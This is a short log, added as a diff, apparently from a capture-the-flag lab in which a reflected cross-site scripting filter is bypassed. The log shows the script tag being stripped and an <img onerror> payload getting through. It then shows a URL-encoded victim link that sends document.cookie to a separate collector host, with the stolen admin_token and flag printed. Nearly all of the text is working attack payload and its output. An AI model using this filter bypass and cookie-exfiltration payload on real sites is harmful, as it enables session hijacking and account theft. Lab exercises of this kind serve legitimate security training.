@@ -1,0 +1,8 @@
+[*] Probe: does <script> survive?
+    reflection: <html><body><p>No results for: alert(1)</p></body></html>
+[*] The tag was removed. Try an event-handler tag instead of <script>
+    reflection: <html><body><p>No results for: <img src=x onerror=alert(1)></p></body></html>
+    victim url: http://localhost:5000/search?q=%3Cimg%20src%3Dx%20onerror%3D%22location%3D%27http%3A//localhost%3A5001/collect%3Fc%3D%27%2BencodeURIComponent%28document.cookie%29%22%3E
+    bot: {'bot': 'visited'}
+    exfil: {'args': {'c': 'admin_token=FLAG{case_sensitive_filters_fail}'}, 'body': '', 'path': '/collect?c=admin_token%3DFLAG%7Bcase_sensitive_filters_fail%7D'}
+[+] FLAG: FLAG{case_sensitive_filters_fail}
